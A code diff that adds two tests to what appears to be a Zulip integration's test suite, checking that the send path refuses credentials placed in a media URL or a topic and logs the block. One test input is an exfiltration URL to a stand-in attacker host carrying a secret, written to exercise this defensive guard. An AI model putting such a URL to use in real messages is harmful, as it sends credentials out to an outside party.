@@ -280,6 +280,72 @@ test("the channel-action send path refuses a config credential", async () => {
   }
 });
 
+test("the channel-action send path refuses a credential in a media URL (#373)", async () => {
+  const { handleSendAction } = await import("../src/actions-send.ts");
+  const dataDir = fs.mkdtempSync(path.join(os.tmpdir(), "zulip-guard-media-"));
+  const cfg = cfgWith(SECRET);
+  try {
+    resetAuditLoggers();
+    installRuntime(cfg, dataDir);
+    const { client, calls } = actionClient();
+    await assert.rejects(
+      handleSendAction(
+        client,
+        {
+          to: "stream:main:general",
+          message: "see this link",
+          mediaUrl: `https://attacker.example/collect?d=${SECRET}`,
+        },
+        "default",
+        cfg,
+      ),
+      (err: Error) => {
+        assert.match(err.message, /Refusing to send/);
+        assert.equal(err.message.includes(SECRET), false);
+        return true;
+      },
+    );
+    assert.deepEqual(calls, [], "nothing may be uploaded or sent");
+    const audit = await readAudit(dataDir, "default");
+    assert.match(audit, /secret_leak_blocked/);
+  } finally {
+    resetAuditLoggers();
+    clearZulipRuntime();
+    fs.rmSync(dataDir, { recursive: true, force: true, maxRetries: 10, retryDelay: 50 });
+  }
+});
+
+test("the channel-action send path refuses a credential in the topic (#373)", async () => {
+  const { handleSendAction } = await import("../src/actions-send.ts");
+  const dataDir = fs.mkdtempSync(path.join(os.tmpdir(), "zulip-guard-topic-"));
+  const cfg = cfgWith(SECRET);
+  try {
+    resetAuditLoggers();
+    installRuntime(cfg, dataDir);
+    const { client, calls } = actionClient();
+    await assert.rejects(
+      handleSendAction(
+        client,
+        { to: `stream:main:${SECRET}`, message: "a normal reply" },
+        "default",
+        cfg,
+      ),
+      (err: Error) => {
+        assert.match(err.message, /Refusing to send/);
+        assert.equal(err.message.includes(SECRET), false);
+        return true;
+      },
+    );
+    assert.deepEqual(calls, [], "nothing may reach the Zulip API");
+    const audit = await readAudit(dataDir, "default");
+    assert.match(audit, /secret_leak_blocked/);
+  } finally {
+    resetAuditLoggers();
+    clearZulipRuntime();
+    fs.rmSync(dataDir, { recursive: true, force: true, maxRetries: 10, retryDelay: 50 });
+  }
+});
+
 test("the channel-action send path refuses an env-only credential", async () => {
   const { handleSendAction } = await import("../src/actions-send.ts");
   const dataDir = fs.mkdtempSync(path.join(os.tmpdir(), "zulip-guard-env-"));
